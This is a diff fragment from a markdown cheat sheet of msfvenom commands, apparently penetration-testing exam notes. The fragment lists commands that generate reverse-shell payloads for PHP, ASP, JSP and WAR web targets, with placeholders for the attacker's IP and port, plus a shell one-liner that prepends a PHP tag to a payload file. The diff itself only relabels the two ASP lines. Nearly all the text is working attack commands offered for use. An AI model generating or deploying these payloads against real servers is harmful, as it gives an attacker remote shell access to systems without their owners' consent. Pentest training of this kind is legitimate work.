@@ -20,8 +20,8 @@
 > * Then we need to add the <?php at the first line of the file so that it will execute as a PHP webpage:
 > * `cat shell.php | pbcopy && echo '<?php ' | tr -d 'n' > shell.php && pbpaste >> shell.php`
 
-* ASP: (Unstaged)  msfvenom -p windows/shell_reverse_tcp LHOST=<Your IP Address> LPORT=4444 -f asp > shell.asp
-* ASP: (Staged - Need Metasploit multi handler)  msfvenom -p windows/shell/reverse_tcp LHOST=<Your IP Address> LPORT=4444 -f asp > shell.asp
+* ASP 1: (Unstaged - Can use netcat)  msfvenom -p windows/shell_reverse_tcp LHOST=<Your IP Address> LPORT=4444 -f asp > shell.asp
+* ASP 2: (Staged - Need Metasploit multi handler)  msfvenom -p windows/shell/reverse_tcp LHOST=<Your IP Address> LPORT=4444 -f asp > shell.asp
 * (Not allowed) ASP: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f asp > shell.asp`
 * JSP: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.jsp`
 * WAR: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f war > shell.war`
